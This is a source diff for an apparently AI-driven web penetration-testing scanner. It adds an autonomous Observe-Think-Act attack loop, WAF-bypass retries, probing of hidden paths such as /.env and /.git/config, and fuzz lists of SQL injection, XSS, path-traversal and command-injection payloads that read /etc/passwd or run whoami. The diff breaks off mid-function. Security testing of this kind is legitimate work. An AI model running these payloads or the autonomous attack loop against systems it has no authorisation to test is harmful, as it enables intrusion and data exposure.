@@ -22,7 +22,7 @@ from convex_client import emit_scan_event, create_scan_record, update_scan_recor
 from sandbox import daytona_manager
 from memory import scan_memory
 from alerts import send_critical_alert, send_report
-from bedrock_client import call_haiku, call_sonnet
+from bedrock_client import call_haiku, call_sonnet, ReActSession
 from sandbox_exploit import run_sandbox_exploit
 from proof_agent import ProofAgent
 
@@ -41,6 +41,13 @@ class ScanState:
         # Feature 6: Intel Board — real-time agent dialogue
         self.intel_board: list[dict] = []
         self._intel_lock = asyncio.Lock()
+        # Feature 15: Cross-agent task delegation
+        self.task_queue: list[dict] = []
+        self._task_lock = asyncio.Lock()
+        # Feature 17: Autonomous scope expansion
+        self.expanded_targets: list[str] = []
+        # Track technique effectiveness for memory
+        self.technique_results: list[dict] = []
 
     async def post_intel(self, from_agent: str, intel_type: str, data: dict, scan_id: str):
         """Post intel to the shared board. Types: credentials, internal_endpoint, leaked_data, session_token, tech_detail"""
@@ -54,6 +61,31 @@ class ScanState:
         if intel_type:
             return [i for i in self.intel_board if i["type"] == intel_type]
         return list(self.intel_board)
+
+    async def delegate_task(self, from_agent: str, to_agent: str, task: str, context: dict, scan_id: str):
+        """Delegate a task from one agent to another via the task queue."""
+        async with self._task_lock:
+            entry = {
+                "from": from_agent, "to": to_agent, "task": task,
+                "context": context, "status": "pending", "timestamp": time.time()
+            }
+            self.task_queue.append(entry)
+            await emit_scan_event(scan_id, "task_delegated", entry, time.time() * 1000)
+
+    def get_pending_tasks(self, agent_name: str) -> list[dict]:
+        """Get pending tasks for a specific agent."""
+        return [t for t in self.task_queue if t["to"] == agent_name and t["status"] == "pending"]
+
+    def complete_task(self, task: dict):
+        """Mark a delegated task as complete."""
+        task["status"] = "completed"
+
+    def record_technique(self, technique: str, target_type: str, success: bool, details: str):
+        """Record whether an attack technique worked for technique memory."""
+        self.technique_results.append({
+            "technique": technique, "target_type": target_type,
+            "success": success, "details": details, "timestamp": time.time()
+        })
 
     async def add_vuln(self, vuln: dict, email: str | None = None):
         """Add a confirmed vuln and emit events immediately."""
@@ -472,6 +504,657 @@ Rules:
         return all_analyzers
 
 
+async def _react_attack_loop(scan_id: str, analyzer_name: str, target_url: str,
+                              attack_surface: AttackSurface, state: ScanState, email: str):
+    """Feature 11: ReAct Attack Loop — multi-turn Observe→Think→Act cycle per analyzer.
+
+    Instead of a fixed payload list, Claude decides what to try next based on
+    previous observations. Each analyzer gets up to 8 turns of autonomous exploration.
+    """
+    REACT_SYSTEM = f"""You are an expert red team operator running a {analyzer_name} attack against a web application.
+You operate in a ReAct (Observe→Think→Act) loop. Each turn, you receive observations from your previous action
+and decide what to do next.
+
+Available actions (return ONLY valid JSON):
+- {{"action": "HTTP", "method": "GET|POST|PUT|DELETE", "path": "/endpoint", "params": {{}}, "headers": {{}}, "body": {{}}, "reasoning": "why"}}
+- {{"action": "ESCALATE", "technique": "name", "payload": "...", "target": "/endpoint", "method": "POST", "reasoning": "why this escalation"}}
+- {{"action": "FUZZ", "path": "/endpoint", "param": "paramname", "wordlist": "sqli|xss|traversal|cmdi", "reasoning": "why fuzz this"}}
+- {{"action": "STOP", "reasoning": "why stop", "findings_summary": "what was found"}}
+
+Rules:
+- Start by probing the most interesting endpoints from the attack surface
+- If you get a 403, try WAF bypass techniques (encoding, header tricks, method switching)
+- If you see an error, dig deeper — errors leak information
+- If a technique partially works, escalate it (e.g., blind SQLi → time-based → UNION-based)
+- Record EVERY interesting observation — even failed attempts reveal information
+- After 2-3 fruitless attempts on one endpoint, move to the next
+- STOP when you've exhausted productive avenues or confirmed a vulnerability
+
+Target: {target_url}
+"""
+
+    # Build initial context from attack surface
+    endpoints_summary = json.dumps([
+        {"path": ep.get("path"), "method": ep.get("method", "GET"), "params": ep.get("params", []),
+         "status": ep.get("statusCode")}
+        for ep in attack_surface.endpoints[:20]
+    ], default=str)
+
+    forms_summary = json.dumps([
+        {"action": f.get("action"), "fields": [fi.get("name") if isinstance(fi, dict) else fi for fi in f.get("fields", [])]}
+        for f in attack_surface.forms[:10]
+    ], default=str)
+
+    intel = state.get_intel()
+    intel_summary = json.dumps(intel[:5], default=str) if intel else "No intel shared yet."
+
+    # Check technique memory for what's worked before
+    tech_stack = json.dumps(attack_surface.tech_stack, default=str)
+    technique_memory = ""
+    try:
+        recalled = await asyncio.to_thread(
+            call_haiku,
+            f"Given tech stack {tech_stack}, what {analyzer_name} techniques are most effective? Be brief, 3-5 bullet points.",
+            "You are a penetration testing technique advisor. Return actionable technique recommendations."
+        )
+        technique_memory = recalled
+        await emit_scan_event(scan_id, "technique_recalled", {
+            "analyzer": analyzer_name, "techniques": recalled[:300],
+        }, time.time() * 1000)
+    except Exception:
+        pass
+
+    initial_prompt = f"""Attack Surface:
+Endpoints: {endpoints_summary[:3000]}
+Forms: {forms_summary[:2000]}
+Intel from other agents: {intel_summary[:1000]}
+Tech Stack: {tech_stack}
+{f'Technique memory: {technique_memory[:500]}' if technique_memory else ''}
+
+Begin your {analyzer_name} attack. What's your first move?"""
+
+    session = ReActSession(system=REACT_SYSTEM, model="haiku", max_turns=8)
+
+    try:
+        response = await asyncio.to_thread(session.send, initial_prompt)
+    except Exception as e:
+        print(f"[react-{analyzer_name}] Initial turn failed: {e}")
+        return
+
+    async with httpx.AsyncClient(follow_redirects=True, timeout=12,
+                                  headers={"User-Agent": "Mozilla/5.0 Phantom/1.0"}) as client:
+        for turn in range(8):
+            try:
+                # Parse Claude's action
+                match = re.search(r'\{.*\}', response, re.DOTALL)
+                if not match:
+                    break
+
+                action_data = json.loads(match.group())
+                action_type = action_data.get("action", "STOP")
+                reasoning = action_data.get("reasoning", "")
+
+                await emit_scan_event(scan_id, "react_thought", {
+                    "analyzer": analyzer_name, "turn": turn + 1,
+                    "reasoning": reasoning[:300], "action_type": action_type,
+                }, time.time() * 1000)
+
+                if action_type == "STOP":
+                    summary = action_data.get("findings_summary", "")
+                    if summary:
+                        await emit_scan_event(scan_id, "react_observation", {
+                            "analyzer": analyzer_name, "turn": turn + 1,
+                            "observation": f"Agent stopped: {summary[:200]}",
+                        }, time.time() * 1000)
+                    break
+
+                elif action_type == "HTTP":
+                    method = action_data.get("method", "GET").upper()
+                    path = action_data.get("path", "/")
+                    params = action_data.get("params", {})
+                    body = action_data.get("body", {})
+                    headers = action_data.get("headers", {})
+                    full_url = path if path.startswith("http") else f"{target_url.rstrip('/')}{path}"
+
+                    await emit_scan_event(scan_id, "react_action", {
+                        "analyzer": analyzer_name, "turn": turn + 1,
+                        "action": "HTTP", "method": method, "path": path,
+                    }, time.time() * 1000)
+
+                    t_start = time.time()
+                    try:
+                        req_headers = {"User-Agent": "Mozilla/5.0 Phantom/1.0"}
+                        req_headers.update(headers)
+                        if method in ("POST", "PUT", "PATCH"):
+                            resp = await client.request(method, full_url, json=body or params, headers=req_headers, timeout=10)
+                        else:
+                            resp = await client.request(method, full_url, params=params, headers=req_headers, timeout=10)
+                        t_dur = (time.time() - t_start) * 1000
+
+                        # WAF bypass on 403
+                        if resp.status_code == 403:
+                            payload_str = json.dumps(body or params, default=str)[:100]
+                            bypass_resp = await _waf_bypass(scan_id, client, path, full_url, method, payload_str, analyzer_name, state)
+                            if bypass_resp:
+                                resp = bypass_resp
+
+                        body_text = resp.text[:2000]
+                        observation = f"HTTP {resp.status_code} | Content-Type: {resp.headers.get('content-type', '?')} | Size: {len(resp.text)} bytes\nHeaders: {dict(list(resp.headers.items())[:10])}\nBody preview: {body_text[:1000]}"
+
+                        await _emit_http_request(scan_id, method, path, resp.status_code, t_dur, f"ReAct-{analyzer_name}", "")
+
+                        # Record technique result
+                        state.record_technique(
+                            f"{method} {path}", analyzer_name,
+                            resp.status_code not in (403, 404, 405),
+                            f"Status: {resp.status_code}"
+                        )
+
+                    except Exception as e:
+                        observation = f"REQUEST FAILED: {str(e)[:200]}"
+
+                    await emit_scan_event(scan_id, "react_observation", {
+                        "analyzer": analyzer_name, "turn": turn + 1,
+                        "observation": observation[:300],
+                    }, time.time() * 1000)
+
+                    response = await asyncio.to_thread(session.inject_observation, observation)
+
+                elif action_type == "ESCALATE":
+                    technique = action_data.get("technique", "")
+                    payload = action_data.get("payload", "")
+                    target_path = action_data.get("target", "/")
+                    method = action_data.get("method", "POST").upper()
+                    full_url = target_path if target_path.startswith("http") else f"{target_url.rstrip('/')}{target_path}"
+
+                    await emit_scan_event(scan_id, "react_escalation", {
+                        "analyzer": analyzer_name, "turn": turn + 1,
+                        "technique": technique, "target": target_path,
+                    }, time.time() * 1000)
+
+                    await _emit_attempt(scan_id, target_path, method, f"ReAct-{technique}", payload)
+
+                    try:
+                        if method in ("POST", "PUT", "PATCH"):
+                            resp = await client.request(method, full_url, data={"payload": payload}, timeout=10)
+                        else:
+                            resp = await client.request(method, full_url, params={"q": payload}, timeout=10)
+
+                        body_text = resp.text[:2000]
+                        observation = f"ESCALATION result: HTTP {resp.status_code} | Size: {len(resp.text)}\nBody: {body_text[:1000]}"
+
+                        state.record_technique(technique, analyzer_name, resp.status_code == 200, f"{resp.status_code}")
+
+                        # Check for vuln indicators
+                        vuln_found = False
+                        body_lower = resp.text.lower()
+                        if analyzer_name == "Injection" and any(ind in body_lower for ind in ["sql syntax", "mysql", "sqlite", "postgresql", "database error"]):
+                            vuln_found = True
+                            await state.add_vuln({
+                                "vulnType": f"SQL Injection ({technique})", "severity": "critical",
+                                "endpoint": target_path, "method": method, "payload": payload,
+                                "proof": f"ReAct escalation: {technique} triggered SQL error (HTTP {resp.status_code})",
+                                "cwe": "CWE-89",
+                            }, email)
+                        elif analyzer_name == "XSS" and payload.lower() in body_lower and "text/html" in resp.headers.get("content-type", ""):
+                            vuln_found = True
+                            await state.add_vuln({
+                                "vulnType": f"XSS ({technique})", "severity": "high",
+                                "endpoint": target_path, "method": method, "payload": payload,
+                                "proof": f"ReAct escalation: {technique} payload reflected unescaped",
+                                "cwe": "CWE-79",
+                            }, email)
+
+                        if vuln_found:
+                            observation += "\n*** VULNERABILITY CONFIRMED ***"
+
+                    except Exception as e:
+                        observation = f"ESCALATION FAILED: {str(e)[:200]}"
+
+                    response = await asyncio.to_thread(session.inject_observation, observation)
+
+                elif action_type == "FUZZ":
+                    fuzz_path = action_data.get("path", "/")
+                    fuzz_param = action_data.get("param", "q")
+                    wordlist_type = action_data.get("wordlist", "sqli")
+                    full_url = fuzz_path if fuzz_path.startswith("http") else f"{target_url.rstrip('/')}{fuzz_path}"
+
+                    FUZZ_LISTS = {
+                        "sqli": ["' OR 1=1--", "' UNION SELECT NULL--", "1' AND '1'='1", "'; DROP TABLE--", "1 OR 1=1", "admin'--"],
+                        "xss": ["<script>alert(1)</script>", "<img src=x onerror=alert(1)>", "javascript:alert(1)", "<svg/onload=alert(1)>"],
+                        "traversal": ["../../../etc/passwd", "..\\..\\..\\windows\\system32\\config\\sam", "....//....//etc/passwd"],
+                        "cmdi": ["; ls", "| cat /etc/passwd", "$(whoami)", "`id`", "; ping -c 1 127.0.0.1"],
+                    }
+                    payloads = FUZZ_LISTS.get(wordlist_type, FUZZ_LISTS["sqli"])
+
+                    await emit_scan_event(scan_id, "react_action", {
+                        "analyzer": analyzer_name, "turn": turn + 1,
+                        "action": "FUZZ", "path": fuzz_path, "wordlist": wordlist_type,
+                        "payload_count": len(payloads),
+                    }, time.time() * 1000)
+
+                    fuzz_results = []
+                    for p in payloads:
+                        try:
+                            resp = await client.get(full_url, params={fuzz_param: p}, timeout=8)
+                            fuzz_results.append(f"  {p[:40]} → HTTP {resp.status_code} ({len(resp.text)} bytes)")
+                            if resp.status_code >= 500:
+                                fuzz_results[-1] += " *** SERVER ERROR ***"
+                        except Exception:
+                            fuzz_results.append(f"  {p[:40]} → TIMEOUT/ERROR")
+
+                    observation = f"FUZZ results for {fuzz_path} ({wordlist_type}):\n" + "\n".join(fuzz_results)
+
+                    await emit_scan_event(scan_id, "react_observation", {
+                        "analyzer": analyzer_name, "turn": turn + 1,
+                        "observation": observation[:300],
+                    }, time.time() * 1000)
+
+                    response = await asyncio.to_thread(session.inject_observation, observation)
+
+                else:
+                    break
+
+            except (json.JSONDecodeError, KeyError) as e:
+                print(f"[react-{analyzer_name}] Parse error on turn {turn}: {e}")
+                break
+            except Exception as e:
+                print(f"[react-{analyzer_name}] Turn {turn} error: {e}")
+                break
+
+
+async def _iterative_deepening(scan_id: str, state: ScanState, attack_surface: AttackSurface,
+                                target_url: str, email: str):
+    """Feature 12: Iterative Deepening — multi-pass scanning where Claude decides what to investigate further.
+
+    After the first pass of analyzers, Claude reviews all findings and observations
+    to identify areas worth deeper investigation (unusual responses, partial vulns,
+    error patterns that suggest further exploitation).
+    """
+    if not state.confirmed_vulns and not state.raw_evidence:
+        return
+
+    await emit_scan_event(scan_id, "deepen_started", {
+        "vuln_count": len(state.confirmed_vulns),
+        "evidence_categories": len(state.raw_evidence),
+    }, time.time() * 1000)
+
+    # Summarize current state for Claude
+    vuln_summary = json.dumps([{
+        "type": v.get("vulnType"), "endpoint": v.get("endpoint"),
+        "severity": v.get("severity"), "verification": v.get("verification", "unverified")
+    } for v in state.confirmed_vulns], default=str)[:4000]
+
+    evidence_summary = json.dumps([{
+        "category": e.get("category"), "test_count": e.get("test_count"),
+        "sample": e.get("results", [])[:3]
+    } for e in state.raw_evidence], default=str)[:4000]
+
+    system = """You are a senior penetration tester reviewing first-pass scan results.
+Identify targets that deserve deeper investigation. Look for:
+1. Endpoints that returned 500 errors (server-side bugs to exploit)
+2. Partial injection indicators (almost-working payloads to escalate)
+3. Unusual response size/timing differences (blind injection candidates)
+4. Endpoints with weak auth that might have more vulns behind them
+5. Error messages that leak internal paths/technology info
+
+Return JSON: {"targets": [{"endpoint": "/path", "method": "GET|POST", "reason": "why investigate", "technique": "what to try", "priority": 1-5}]}
+Max 5 targets. Only include genuinely promising leads."""
+
+    prompt = f"Current vulns: {vuln_summary}\n\nRaw evidence: {evidence_summary}"
+
+    try:
+        raw = await asyncio.to_thread(call_sonnet, prompt, system)
+        match = re.search(r'\{.*\}', raw, re.DOTALL)
+        if not match:
+            return
+
+        plan = json.loads(match.group())
+        targets = plan.get("targets", [])
+        if not targets:
+            return
+
+        async with httpx.AsyncClient(follow_redirects=True, timeout=12,
+                                      headers={"User-Agent": "Mozilla/5.0 Phantom/1.0"}) as client:
+            for target in sorted(targets, key=lambda t: t.get("priority", 5))[:5]:
+                endpoint = target.get("endpoint", "/")
+                method = target.get("method", "GET").upper()
+                reason = target.get("reason", "")
+                technique = target.get("technique", "")
+                full_url = endpoint if endpoint.startswith("http") else f"{target_url.rstrip('/')}{endpoint}"
+
+                await emit_scan_event(scan_id, "deepen_target", {
+                    "endpoint": endpoint, "method": method,
+                    "reason": reason[:200], "technique": technique[:100],
+                }, time.time() * 1000)
+
+                # Run a focused ReAct loop on this specific target
+                focused_surface = AttackSurface(
+                    endpoints=[{"path": endpoint, "method": method, "params": [], "statusCode": 200}],
+                    forms=[], auth_flows=[], api_routes=[], tech_stack=attack_surface.tech_stack,
+                    subdomains=[], cookies=attack_surface.cookies, headers=attack_surface.headers,
+                    endpoint_headers={}
+                )
+
+                vulns_before = len(state.confirmed_vulns)
+                await _react_attack_loop(scan_id, f"Deepen-{technique[:20]}", target_url, focused_surface, state, email)
+                vulns_after = len(state.confirmed_vulns)
+
+                await emit_scan_event(scan_id, "deepen_result", {
+                    "endpoint": endpoint, "technique": technique[:100],
+                    "new_vulns": vulns_after - vulns_before,
+                }, time.time() * 1000)
+
+    except Exception as e:
+        print(f"[deepen-error] {e}")
+        traceback.print_exc()
+
+
+async def _adversarial_critique(scan_id: str, state: ScanState, target_url: str):
+    """Feature 14: Adversarial Self-Critique — a skeptic agent challenges each finding.
+
+    A separate Claude instance reviews each confirmed vulnerability and tries to
+    poke holes in it. This eliminates false positives and strengthens real findings.
+    """
+    vulns = state.confirmed_vulns
+    if not vulns:
+        return
+
+    await emit_scan_event(scan_id, "agent_thought", {
+        "thought": f"Adversarial critic reviewing {len(vulns)} findings for false positives..."
+    }, time.time() * 1000)
+
+    system = """You are a skeptical security reviewer. Your job is to challenge vulnerability findings
+and identify false positives. For each finding, evaluate:
+
+1. Is the evidence strong enough to confirm this vulnerability?
+2. Could there be an innocent explanation for the observed behavior?
+3. Is the severity correctly classified?
+
+Return JSON: {"verdict": "CONFIRMED|DOWNGRADE|REJECT", "confidence": 0-100,
+"reasoning": "why", "adjusted_severity": "critical|high|medium|low|null"}
+
+Be rigorous but fair. Real vulnerabilities should be confirmed. Only reject findings
+with clear evidence of false positive (e.g., error messages that are generic framework responses,
+not actual injection indicators)."""
+
+    rejected = 0
+    downgraded = 0
+
+    for i, vuln in enumerate(vulns[:15]):  # Review up to 15
+        try:
+            prompt = f"""Review this finding:
+- Type: {vuln.get('vulnType')}
+- Severity: {vuln.get('severity')}
+- Endpoint: {vuln.get('method')} {vuln.get('endpoint')}
+- Payload: {vuln.get('payload', '')[:200]}
+- Proof: {vuln.get('proof', '')[:300]}
+- CWE: {vuln.get('cwe', '')}
+- Verification: {vuln.get('verification', 'none')}"""
+
+            raw = await asyncio.to_thread(call_haiku, prompt, system)
+            match = re.search(r'\{.*\}', raw, re.DOTALL)
+            if not match:
+                continue
+
+            review = json.loads(match.group())
+            verdict = review.get("verdict", "CONFIRMED")
+            confidence = review.get("confidence", 50)
+            reasoning = review.get("reasoning", "")
+            adjusted_severity = review.get("adjusted_severity")
+
+            await emit_scan_event(scan_id, "adversarial_challenge", {
+                "vuln_index": i, "vuln_type": vuln.get("vulnType"),
+                "verdict": verdict, "confidence": confidence,
+                "reasoning": reasoning[:200],
+            }, time.time() * 1000)
+
+            if verdict == "REJECT" and confidence >= 70:
+                vuln["adversarial_verdict"] = "rejected"
+                vuln["adversarial_reasoning"] = reasoning
+                rejected += 1
+            elif verdict == "DOWNGRADE" and adjusted_severity:
+                vuln["severity"] = adjusted_severity
+                vuln["adversarial_verdict"] = "downgraded"
+                vuln["adversarial_reasoning"] = reasoning
+                downgraded += 1
+            else:
+                vuln["adversarial_verdict"] = "confirmed"
+
+        except Exception as e:
+            print(f"[adversarial-error] vuln {i}: {e}")
+            continue
+
+    # Remove rejected vulns
+    if rejected > 0:
+        state.confirmed_vulns = [v for v in state.confirmed_vulns if v.get("adversarial_verdict") != "rejected"]
+
+    # Recalculate risk score
+    state.risk_score = min(100, sum(
+        SEVERITY_WEIGHTS.get(v.get("severity", "medium"), 2)
+        for v in state.confirmed_vulns
+    ))
+
+    await emit_scan_event(scan_id, "adversarial_verdict", {
+        "reviewed": min(len(vulns), 15),
+        "rejected": rejected, "downgraded": downgraded,
+        "remaining": len(state.confirmed_vulns),
+        "adjusted_risk_score": state.risk_score,
+    }, time.time() * 1000)
+
+    await emit_scan_event(scan_id, "risk_score_update", {
+        "score": state.risk_score
+    }, time.time() * 1000)
+
+
+async def _process_delegated_tasks(scan_id: str, state: ScanState, target_url: str, email: str):
+    """Feature 15: Process cross-agent delegated tasks.
+
+    After all analyzers complete, check the task queue for any tasks that agents
+    delegated to each other and execute them.
+    """
+    tasks = [t for t in state.task_queue if t["status"] == "pending"]
+    if not tasks:
+        return
+
+    await emit_scan_event(scan_id, "agent_thought", {
+        "thought": f"Processing {len(tasks)} cross-agent delegated tasks..."
+    }, time.time() * 1000)
+
+    async with httpx.AsyncClient(follow_redirects=True, timeout=12,
+                                  headers={"User-Agent": "Mozilla/5.0 Phantom/1.0"}) as client:
+        for task in tasks[:10]:  # Max 10 delegated tasks
+            try:
+                task_desc = task.get("task", "")
+                context = task.get("context", {})
+                from_agent = task.get("from", "")
+                to_agent = task.get("to", "")
+
+                # Use Claude to interpret and execute the task
+                system = f"""You are the {to_agent} agent. Another agent ({from_agent}) has delegated a task to you.
+Execute the task and return results as JSON:
+{{"action": "HTTP", "method": "GET|POST", "url": "full_url", "params": {{}}, "body": {{}}}}
+or {{"action": "SKIP", "reason": "why skip"}}"""
+
+                prompt = f"Task: {task_desc}\nContext: {json.dumps(context, default=str)[:1000]}\nTarget: {target_url}"
+
+                raw = await asyncio.to_thread(call_haiku, prompt, system)
+                match = re.search(r'\{.*\}', raw, re.DOTALL)
+                if not match:
+                    state.complete_task(task)
+                    continue
+
+                action = json.loads(match.group())
+                if action.get("action") == "HTTP":
+                    url = action.get("url", target_url)
+                    method = action.get("method", "GET").upper()
+                    if method in ("POST", "PUT"):
+                        resp = await client.request(method, url, json=action.get("body", {}), timeout=10)
+                    else:
+                        resp = await client.request(method, url, params=action.get("params", {}), timeout=10)
+
+                    # Post result as intel
+                    await state.post_intel(to_agent, "task_result", {
+                        "original_task": task_desc[:100],
+                        "status": resp.status_code,
+                        "body_preview": resp.text[:200],
+                    }, scan_id)
+
+                state.complete_task(task)
+
+            except Exception as e:
+                print(f"[delegated-task-error] {e}")
+                state.complete_task(task)
+
+
+async def _autonomous_scope_expansion(scan_id: str, state: ScanState, attack_surface: AttackSurface,
+                                       target_url: str):
+    """Feature 17: Autonomous Scope Expansion — discover additional attack vectors.
+
+    After initial analysis, look for related endpoints, API versions, and hidden paths
+    that weren't found during recon. Use findings from confirmed vulns to guide discovery.
+    """
+    parsed = urlparse(target_url)
+    base_url = f"{parsed.scheme}://{parsed.netloc}"
+
+    await emit_scan_event(scan_id, "agent_thought", {
+        "thought": "Expanding attack scope — searching for hidden paths, API versions, and related endpoints..."
+    }, time.time() * 1000)
+
+    # Common hidden paths to probe
+    hidden_paths = [
+        "/.env", "/.git/config", "/robots.txt", "/sitemap.xml",
+        "/api/swagger.json", "/api/docs", "/api/openapi.json",
+        "/graphql", "/api/graphql", "/.well-known/security.txt",
+        "/admin", "/dashboard", "/debug", "/health", "/status",
+        "/api/v2/", "/api/v1/", "/api/internal/",
+        "/backup", "/dump", "/.DS_Store", "/wp-admin",
+        "/actuator", "/actuator/health", "/actuator/env",
+        "/server-status", "/server-info",
+    ]
+
+    # API version discovery based on existing endpoints
+    existing_paths = {ep.get("path", "") for ep in attack_surface.endpoints}
+    version_expansions = []
+    for path in existing_paths:
+        if "/v1/" in path:
+            version_expansions.append(path.replace("/v1/", "/v2/"))
+            version_expansions.append(path.replace("/v1/", "/v3/"))
+        elif "/v2/" in path:
+            version_expansions.append(path.replace("/v2/", "/v1/"))
+            version_expansions.append(path.replace("/v2/", "/v3/"))
+
+    all_probes = hidden_paths + version_expansions[:20]
+    discovered = []
+
+    async with httpx.AsyncClient(follow_redirects=False, timeout=8,
+                                  headers={"User-Agent": "Mozilla/5.0 Phantom/1.0"}) as client:
+        sem = asyncio.Semaphore(10)
+
+        async def probe(path):
+            async with sem:
+                full_url = f"{base_url}{path}"
+                try:
+                    resp = await client.get(full_url, timeout=6)
+                    if resp.status_code in (200, 301, 302, 401, 403):
+                        return {"path": path, "status": resp.status_code, "size": len(resp.text),
+                                "content_type": resp.headers.get("content-type", "")}
+                except Exception:
+                    pass
+                return None
+
+        results = await asyncio.gather(*[probe(p) for p in all_probes], return_exceptions=True)
+
+        for r in results:
+            if isinstance(r, dict):
+                discovered.append(r)
+
+    if discovered:
+        # Filter for interesting findings (not just generic 404 pages)
+        interesting = [d for d in discovered if d["status"] != 404]
+        state.expanded_targets.extend([d["path"] for d in interesting])
+
+        for d in interesting[:10]:
+            await emit_scan_event(scan_id, "scope_expansion", {
+                "path": d["path"], "status": d["status"],
+                "content_type": d.get("content_type", ""),
+                "size": d.get("size", 0),
+            }, time.time() * 1000)
+
+            # High-value discoveries
+            if d["path"] in ("/.env", "/.git/config") and d["status"] == 200:
+                await state.add_vuln({
+                    "vulnType": "Sensitive File Exposure",
+                    "severity": "critical",
+                    "endpoint": d["path"],
+                    "method": "GET",
+                    "payload": f"Direct access to {d['path']}",
+                    "proof": f"Sensitive file accessible (HTTP {d['status']}, {d['size']} bytes)",
+                    "cwe": "CWE-538",
+                })
+            elif d["path"] in ("/api/swagger.json", "/api/openapi.json", "/api/docs") and d["status"] == 200:
+                await state.post_intel("ScopeExpansion", "tech_detail", {
+                    "type": "api_docs", "path": d["path"]
+                }, scan_id)
+            elif d["path"] in ("/actuator/env", "/actuator") and d["status"] == 200:
+                await state.add_vuln({
+                    "vulnType": "Actuator Exposure",
+                    "severity": "high",
+                    "endpoint": d["path"],
+                    "method": "GET",
+                    "payload": f"Direct access to {d['path']}",
+                    "proof": f"Spring Actuator endpoint exposed (HTTP {d['status']})",
+                    "cwe": "CWE-200",
+                })
+
+        await emit_scan_event(scan_id, "agent_thought", {
+            "thought": f"Scope expansion found {len(interesting)} accessible hidden paths"
+        }, time.time() * 1000)
+
+
+async def _save_technique_memory(scan_id: str, state: ScanState, target_url: str):
+    """Feature 16: Save technique effectiveness data to Supermemory for future scans."""
+    if not state.technique_results:
+        return
+
+    try:
+        # Summarize what worked and what didn't
+        successful = [t for t in state.technique_results if t["success"]]
+        failed = [t for t in state.technique_results if not t["success"]]
+
+        tech_summary = {
+            "scan_id": scan_id,
+            "target": target_url,
+            "tech_stack": {},  # Will be filled if available
+            "successful_techniques": [
+                {"technique": t["technique"], "target_type": t["target_type"], "details": t["details"]}
+                for t in successful[:20]
+            ],
+            "failed_techniques": [
+                {"technique": t["technique"], "target_type": t["target_type"]}
+                for t in failed[:10]
+            ],
+        }
+
+        await emit_scan_event(scan_id, "technique_learned", {
+            "successful_count": len(successful),
+            "failed_count": len(failed),
+            "top_techniques": [t["technique"] for t in successful[:5]],
+        }, time.time() * 1000)
+
+        # Save to Supermemory
+        await scan_memory.save_scan_findings(target_url, {
+            "scan_id": scan_id,
+            "date": datetime.utcnow().isoformat(),
+            "technique_memory": tech_summary,
+            "vulns": [dict(v) for v in state.confirmed_vulns],
+            "clean": [],
+        })
+
+    except Exception as e:
+        print(f"[technique-memory-error] {e}")
+
+
 async def run_scan(scan_id: str, target_url: str, email: str):
     """Execute the full Phantom scan pipeline."""
     start_time = time.time()
@@ -556,6 +1239,29 @@ async def run_scan(scan_id: str, target_url: str, email: str):
         # Also check security headers (deep analysis)
         await _check_security_headers_deep(attack_surface, state, scan_id, target_url, email)
 
+        # Phase 3.1: ReAct Attack Loops — autonomous multi-turn attack per analyzer
+        await emit_scan_event(scan_id, "agent_thought", {
+            "thought": "Launching ReAct autonomous attack loops for deeper exploitation..."
+        }, time.time() * 1000)
+        react_analyzers = [name for name, _ in analyzers if name in ("Injection", "XSS", "Auth")]
+        react_tasks = [
+            _react_attack_loop(scan_id, name, target_url, attack_surface, state, email)
+            for name in react_analyzers
+        ]
+        await asyncio.gather(*react_tasks, return_exceptions=True)
+
+        # Phase 3.15: Process delegated tasks from cross-agent communication
+        try:
+            await _process_delegated_tasks(scan_id, state, target_url, email)
+        except Exception as e:
+            print(f"[delegated-tasks-error] {e}")
+
+        # Phase 3.2: Autonomous Scope Expansion — discover hidden paths and API versions
+        try:
+            await _autonomous_scope_expansion(scan_id, state, attack_surface, target_url)
+        except Exception as e:
+            print(f"[scope-expansion-error] {e}")
+
         # Phase 3.25: Finding Verification — second agent reproduces each vuln
         if state.confirmed_vulns:
             await emit_scan_event(scan_id, "agent_thought", {
@@ -566,6 +1272,24 @@ async def run_scan(scan_id: str, target_url: str, email: str):
             except Exception as e:
                 print(f"[verify-phase-error] {e}")
                 traceback.print_exc()
+
+        # Phase 3.3: Adversarial Self-Critique — skeptic agent challenges findings
+        if state.confirmed_vulns:
+            await emit_scan_event(scan_id, "agent_thought", {
+                "thought": f"Adversarial critic reviewing {len(state.confirmed_vulns)} findings..."
+            }, time.time() * 1000)
+            try:
+                await _adversarial_critique(scan_id, state, target_url)
+            except Exception as e:
+                print(f"[adversarial-error] {e}")
+                traceback.print_exc()
+
+        # Phase 3.4: Iterative Deepening — Claude decides what to investigate further
+        try:
+            await _iterative_deepening(scan_id, state, attack_surface, target_url, email)
+        except Exception as e:
+            print(f"[deepen-error] {e}")
+            traceback.print_exc()
 
         # Phase 3.5: Exploit Chains — chain confirmed vulns together
         if len(state.confirmed_vulns) >= 2:
@@ -609,7 +1333,12 @@ async def run_scan(scan_id: str, target_url: str, email: str):
             except Exception as e:
                 print(f"[report-email-error] {e}")
 
-        # Save to Supermemory
+        # Save technique memory + findings to Supermemory
+        try:
+            await _save_technique_memory(scan_id, state, target_url)
+        except Exception as e:
+            print(f"[technique-memory-save-error] {e}")
+
         clean_endpoints = [
             ep.get("path", "") for ep in attack_surface.endpoints
             if ep.get("path", "") not in [v.get("endpoint") for v in state.confirmed_vulns]
@@ -1023,6 +1752,66 @@ async def _analyze_injection(attack_surface: AttackSurface, state: ScanState, sc
                 except Exception:
                     continue
 
+        # Fallback: When no forms found, test API endpoints with POST + JSON injection
+        if not attack_surface.forms:
+            api_endpoints = [ep for ep in attack_surface.endpoints
+                            if re.match(r'^/(api|rest|v\d+)/', ep.get("path", ""))]
+            # Also include any endpoint that returned JSON
+            for ep in attack_surface.endpoints:
+                if "application/json" in ep.get("contentType", "") and ep not in api_endpoints:
+                    api_endpoints.append(ep)
+
+            common_field_sets = [
+                ["email", "password"],
+                ["username", "password"],
+                ["q"], ["search"], ["id"],
+            ]
+
+            for ep in api_endpoints[:20]:  # Cap at 20
+                path = ep.get("path", "/")
+                full_url = f"{target_url.rstrip('/')}{path}"
+
+                for payload, vuln_type in payloads[:2]:
+                    for field_set in common_field_sets[:3]:
+                        json_data = {f: payload for f in field_set}
+                        await _emit_attempt(scan_id, path, "POST", vuln_type, payload)
+                        try:
+                            t_start = time.time()
+                            resp = await client.post(full_url, json=json_data, timeout=10)
+                            t_dur = (time.time() - t_start) * 1000
+                            body = resp.text.lower()
+                            tests_run += 1
+
+                            anomaly = ""
+                            if any(ind in body for ind in sql_indicators):
+                                anomaly = "SQL error in response"
+                            elif resp.status_code >= 500:
+                                anomaly = f"Server error {resp.status_code}"
+
+                            if anomaly:
